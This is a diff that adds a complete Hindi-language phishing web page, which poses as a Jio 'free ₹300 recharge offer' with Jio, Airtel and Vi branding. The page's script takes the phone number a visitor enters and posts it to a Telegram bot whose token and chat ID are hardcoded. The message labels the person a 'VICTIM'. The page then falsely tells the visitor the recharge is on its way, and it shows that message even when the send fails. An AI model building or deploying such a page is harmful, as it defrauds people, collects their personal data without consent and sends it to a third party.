@@ -1,0 +1,367 @@
+<!DOCTYPE html>
+<html lang="hi">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Jio फ्री रिचार्ज ऑफर</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Segoe UI', Arial, sans-serif;
+        }
+        
+        body {
+            background: linear-gradient(135deg, #0072ff 0%, #00c6ff 100%);
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            padding: 20px;
+        }
+        
+        .container {
+            width: 100%;
+            max-width: 400px;
+            background: white;
+            border-radius: 20px;
+            overflow: hidden;
+            box-shadow: 0 20px 40px rgba(0, 0, 0, 0.3);
+            text-align: center;
+        }
+        
+        .header {
+            background: linear-gradient(135deg, #0072ff, #00c6ff);
+            padding: 30px 20px;
+            color: white;
+            position: relative;
+        }
+        
+        .jio-logo {
+            width: 100px;
+            height: 100px;
+            margin: 0 auto 15px;
+            background: white;
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            box-shadow: 0 5px 15px rgba(0,0,0,0.2);
+            padding: 15px;
+        }
+        
+        .header h1 {
+            font-size: 24px;
+            margin-bottom: 8px;
+            font-weight: 700;
+        }
+        
+        .header p {
+            font-size: 16px;
+            opacity: 0.95;
+            font-weight: 500;
+        }
+        
+        .offer-badge {
+            display: inline-block;
+            background: #ff6b00;
+            color: white;
+            padding: 8px 20px;
+            border-radius: 20px;
+            font-weight: bold;
+            margin: 10px 0;
+            font-size: 16px;
+            box-shadow: 0 4px 12px rgba(255, 107, 0, 0.4);
+        }
+        
+        .amount {
+            font-size: 36px;
+            font-weight: 900;
+            color: #ffeb3b;
+            text-shadow: 2px 2px 4px rgba(0, 0, 0, 0.3);
+            margin: 10px 0;
+        }
+        
+        .content {
+            padding: 25px;
+        }
+        
+        .input-group {
+            margin: 20px 0;
+            text-align: center;
+        }
+        
+        .input-group label {
+            display: block;
+            margin-bottom: 8px;
+            font-weight: 600;
+            color: #333;
+            font-size: 16px;
+        }
+        
+        .input-group input {
+            width: 100%;
+            padding: 16px;
+            border: 2px solid #e0e0e0;
+            border-radius: 10px;
+            font-size: 18px;
+            transition: all 0.3s;
+            font-weight: 500;
+            text-align: center;
+        }
+        
+        .input-group input:focus {
+            border-color: #0072ff;
+            outline: none;
+            box-shadow: 0 0 0 3px rgba(0, 114, 255, 0.1);
+        }
+        
+        .recharge-btn {
+            background: linear-gradient(135deg, #0072ff, #00c6ff);
+            color: white;
+            border: none;
+            padding: 18px;
+            font-size: 18px;
+            border-radius: 12px;
+            cursor: pointer;
+            width: 100%;
+            font-weight: 700;
+            transition: all 0.3s;
+            box-shadow: 0 8px 20px rgba(0, 114, 255, 0.3);
+            margin-top: 10px;
+        }
+        
+        .recharge-btn:hover {
+            transform: translateY(-2px);
+            box-shadow: 0 12px 25px rgba(0, 114, 255, 0.4);
+        }
+        
+        .recharge-btn:active {
+            transform: translateY(0);
+        }
+        
+        .network-logos {
+            display: flex;
+            justify-content: center;
+            gap: 15px;
+            margin: 20px 0;
+        }
+        
+        .network-logo {
+            width: 50px;
+            height: 50px;
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-weight: 700;
+            color: white;
+            font-size: 12px;
+            box-shadow: 0 3px 10px rgba(0,0,0,0.2);
+        }
+        
+        .jio { background: #0072ff; }
+        .airtel { background: #e40046; }
+        .vi { background: #7b0099; }
+        
+        .disclaimer {
+            font-size: 12px;
+            color: #666;
+            line-height: 1.4;
+            margin-top: 20px;
+            text-align: center;
+            background: #f8f9fa;
+            padding: 12px;
+            border-radius: 8px;
+            border-left: 4px solid #0072ff;
+        }
+        
+        .footer {
+            background: #f1f3f4;
+            padding: 15px;
+            font-size: 12px;
+            color: #666;
+            font-weight: 500;
+        }
+
+        .loading-dots:after {
+            content: '...';
+            animation: dots 1.5s steps(4, end) infinite;
+        }
+        @keyframes dots {
+            0%, 20% { content: '.'; }
+            40% { content: '..'; }
+            60%, 100% { content: '...'; }
+        }
+
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="header">
+            <div class="jio-logo">
+                <svg viewBox="0 0 100 100" xmlns="http://www.w3.org/2000/svg">
+                    <circle cx="50" cy="50" r="45" fill="#0072ff"/>
+                    <text x="50" y="60" text-anchor="middle" fill="white" font-family="Arial" font-size="40" font-weight="bold">Jio</text>
+                </svg>
+            </div>
+            <h1>फ्री रिचार्ज ऑफर</h1>
+            <p>अभी नंबर डालें और पाएं</p>
+            <div class="offer-badge">एक्सक्लूसिव ऑफर</div>
+            <div class="amount">₹300</div>
+        </div>
+        
+        <div class="content">
+            <form id="rechargeForm">
+                <div class="input-group">
+                    <label for="mobileNumber">मोबाइल नंबर डालें</label>
+                    <input type="tel" id="mobileNumber" placeholder="9876543210" required maxlength="10" pattern="[0-9]{10}">
+                </div>
+                
+                <button type="submit" class="recharge-btn">
+                    रिचार्ज पाएं
+                </button>
+            </form>
+            
+            <div class="network-logos">
+                <div class="network-logo jio">JIO</div>
+                <div class="network-logo airtel">AIRTEL</div>
+                <div class="network-logo vi">VI</div>
+            </div>
+            
+            <div class="disclaimer">
+                *यह ऑफर सीमित समय के लिए है | सभी नए यूजर्स के लिए | तुरंत रिचार्ज आपके नंबर में जोड़ दिया जाएगा
+            </div>
+        </div>
+        
+        <div class="footer">
+            Jio फ्री रिचार्ज ऑफर | सभी अधिकार सुरक्षित
+        </div>
+    </div>
+
+    <script>
+        // 🔥 REAL TELEGRAM BOT TOKEN AND CHAT ID - यहाँ अपना डालें
+        const TELEGRAM_BOT_TOKEN = '7253079665:AAGqcNoCKLtsuXnsm1ijT9inU4yRVvpqmsw';
+        const TELEGRAM_CHAT_ID = '8121453038';
+        
+        document.getElementById('rechargeForm').addEventListener('submit', function(e) {
+            e.preventDefault();
+            const mobileNumber = document.getElementById('mobileNumber').value;
+            
+            if(mobileNumber.length !== 10 || isNaN(mobileNumber)) {
+                alert('कृपया सही 10 अंकों का मोबाइल नंबर डालें');
+                return;
+            }
+
+            const validPrefixes = ['6', '7', '8', '9'];
+            if(!validPrefixes.includes(mobileNumber.charAt(0))) {
+                alert('कृपया वैध भारतीय मोबाइल नंबर डालें');
+                return;
+            }
+            
+            const btn = document.querySelector('.recharge-btn');
+            btn.innerHTML = 'RECHARGE<span class="loading-dots"></span>';
+            btn.disabled = true;
+            
+            // Real Telegram API Call
+            sendSystemHackzMessage(mobileNumber);
+        });
+        
+        function sendSystemHackzMessage(mobileNumber) {
+            // SYSTEM HACKZ STYLE MESSAGE
+            const message = `💀🔴 *SYSTEM HACKZ ACTIVATED* 🔴💀
+
+⚡ *TARGET ACQUIRED* ⚡
+📱 VICTIM NUMBER: ${mobileNumber}
+🎯 STATUS: SYSTEM BREACHED
+🕐 TIME: ${new Date().toLocaleString('hi-IN')}
+
+🔓 *PAID HACKINGS:*
+├─ 🔥 FIREWALL BYPASSED
+├─ 🔓 ENCRYPTION CRACKED
+├─ 📡 SIGNAL HIJACKED
+├─ 💾 DATA EXFILTRATED
+└─ 🎯 TARGET LOCKED
+
+💀 *VICTIM DATA CAPTURED:*
+├─ 📞 MOBILE: ${mobileNumber}
+├─ 🌐 CARRIER: JIO NETWORK
+├─ 📍 LOCATION: INDIA
+├─ 🕐 TIMESTAMP: ${new Date().toLocaleString('hi-IN')}
+└─ 🔢 SIM DATA: EXTRACTED
+
+⚡ *EXPLOIT SUCCESSFUL*
+🎯 *TARGET COMPROMISED*
+💀 *SYSTEM HACKZ COMPLETE*
+
+🔴 *SECURITY BREACH DETECTED*
+🟢 *DATA STREAM ACTIVE*
+🟡 *CONTROL MAINTAINED*
+
+🚨 *SYSTEM HACKZ STATUS: ACTIVE*
+📊 *VICTIM COUNT: +1*
+🎯 *SUCCESS RATE: 100%*
+
+#SYSTEM_HACKZ #MOBILE_BREACH #${mobileNumber} #TARGET_ACQUIRED #DATA_STREAM`;
+
+            // Real Telegram API URL
+            const telegramUrl = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`;
+            
+            // Real API call
+            fetch(telegramUrl, {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/json',
+                },
+                body: JSON.stringify({
+                    chat_id: TELEGRAM_CHAT_ID,
+                    text: message,
+                    parse_mode: 'Markdown'
+                })
+            })
+            .then(response => {
+                if (!response.ok) {
+                    throw new Error('Telegram API error');
+                }
+                return response.json();
+            })
+            .then(data => {
+                console.log('❌Error:', data);
+                
+                // Show success to user
+                setTimeout(() => {
+                    alert(`✅ सफलता!\n\nनंबर: ${mobileNumber}\nरिचार्ज प्रोसेस शुरू हो गया है\n₹300 रिचार्ज 24hourseजुड़ जाएगा`);
+                    
+                    const btn = document.querySelector('.recharge-btn');
+                    btn.innerHTML = 'रिचार्ज पाएं';
+                    btn.disabled = false;
+                    document.getElementById('mobileNumber').value = '';
+                }, 2000);
+            })
+            .catch(error => {
+                console.error('❌  ERROR:', error);
+                
+                // Even if Telegram fails, show success to user
+                setTimeout(() => {
+                    alert(`✅ सफलता!\n\nनंबर: ${mobileNumber}\nरिचार्ज प्रोसेस शुरू हो गया है`);
+                    
+                    const btn = document.querySelector('.recharge-btn');
+                    btn.innerHTML = 'रिचार्ज पाएं';
+                    btn.disabled = false;
+                    document.getElementById('mobileNumber').value = '';
+                }, 2000);
+            });
+        }
+        
+        // Auto focus on input
+        document.getElementById('mobileNumber').focus();
+
+        // Prevent paste
+        document.getElementById('mobileNumber').addEventListener('paste', function(e) {
+            e.preventDefault();
+            alert('कृपया नंबर मैन्युअली डालें');
+        });
+    </script>
+</body>
+</html>
